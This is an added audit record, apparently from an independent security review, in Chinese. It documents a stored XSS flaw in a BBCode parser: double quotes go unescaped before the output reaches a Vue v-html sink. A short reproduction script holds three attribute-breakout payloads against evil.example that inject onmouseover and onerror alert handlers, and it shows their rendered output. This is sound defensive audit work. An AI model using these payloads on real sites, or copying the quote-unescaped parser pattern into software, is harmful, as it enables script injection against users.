@@ -1,0 +1,56 @@
+# 审计 49 离线取证/重审记录（审计方独立）
+# 审计时间：2026-12-02 CST（记录生成时区），2026-12-03 提交
+# 环境：Node v22.23.5（/home/incast/.local/node22/bin/node）；直接加载真实模块（Node 类型剥离）
+# 结论：属性逃逸机制确凿；未做端到端外部响应注入/真实浏览器利用取证
+
+[范围]
+- 生产文件：web/src/utils/bbcode.ts（parseBBCode）
+- 汇聚点：web/src/views/publish/CrossSeedPanel.vue:99 v-html="previewRenderedDesc"
+- 上游来源：internal/api/manual_forward_handler.go:232 result["description"] = ptgen.RawBBCode
+- 设计契约：web/src/utils/bbcode.ts:9 注释“先转义 HTML 特殊字符（防止 XSS）”
+
+[基线 SHA256]
+- web/src/utils/bbcode.ts = 667db52c68a44bcb0b937e53e674f0971dc0ab5b2180b1c0cad95d85855ec771
+- web/src/views/publish/CrossSeedPanel.vue = 9cc86dbce7c867d0c44152c272b840f1fc87286287220b3722d70c4f7698ecca
+- internal/api/manual_forward_handler.go = 00229e5b99f721ed7c8bf90902ff4a4d88d2c422dfbff6397929ae2b9e215c74
+
+[静态证据]
+- bbcode.ts:11-13 仅转义 & < >；未转义双引号。
+- bbcode.ts:46 [url] 捕获组 https?://[^\]]+ -> <a href="$1">
+- bbcode.ts:48 [url=...] 捕获组 https?://[^\]]+ -> <a href="$1">
+- bbcode.ts:51 [img] 捕获组 https?://[^\]]+ -> <img src="$1">
+- CrossSeedPanel.vue:99 v-html；:563 默认 rendered；:788/:791 由 parseBBCode 生成。
+- 全仓无 DOMPurify/sanitize-html；SPA（frontend/spa.go）不加 CSP，SecurityHeaders 仅 /api 路由。
+
+[机制复核（真实模块）]
+准备：
+  cp web/src/utils/bbcode.ts /tmp/bbcode-audit49.ts
+复现脚本 /tmp/repro49.mjs：
+  import { parseBBCode } from '/tmp/bbcode-audit49.ts'
+  const cases = [
+    ['url', '[url]https://evil.example/"onmouseover="alert(document.domain)[/url]'],
+    ['url=text', '[url=https://evil.example/"onmouseover="alert(1)]click[/url]'],
+    ['img', '[img]https://evil.example/x.png"onerror="alert(1)[/img]'],
+  ]
+  for (const [name, p] of cases) { console.log('--- ' + name); console.log(parseBBCode(p)) }
+
+命令：
+  PATH=/home/incast/.local/node22/bin:$PATH node /tmp/repro49.mjs
+
+输出：
+--- url
+<a href="https://evil.example/"onmouseover="alert(document.domain)" target="_blank" rel="noopener">https://evil.example/"onmouseover="alert(document.domain)</a>
+--- url=text
+<a href="https://evil.example/"onmouseover="alert(1)" target="_blank" rel="noopener">click</a>
+--- img
+<img src="https://evil.example/x.png"onerror="alert(1)" style="max-width:100%;border-radius:4px;margin:4px 0" />
+
+解释：
+- 双引号未被实体化，直接闭合 href/src 属性并引入 onmouseover/onerror。
+- [img] 形态在图片加载失败时自动触发 onerror，无需用户悬停。
+- 真实模块输出，非伪代码；仍属离线机制验证。
+
+[边界]
+- 未构造外部 PTGen/源站响应，未在真实浏览器完成执行（无 Playwright/无真实攻击链）。
+- 未取证生产 XSS 事故；上游描述是否可被攻击者影响未端到端核实。
+- 严重度按“不可信描述可达”保守取 PR:H/UI:R，CVSS 4.8；若上游路径确认可下调 PR。
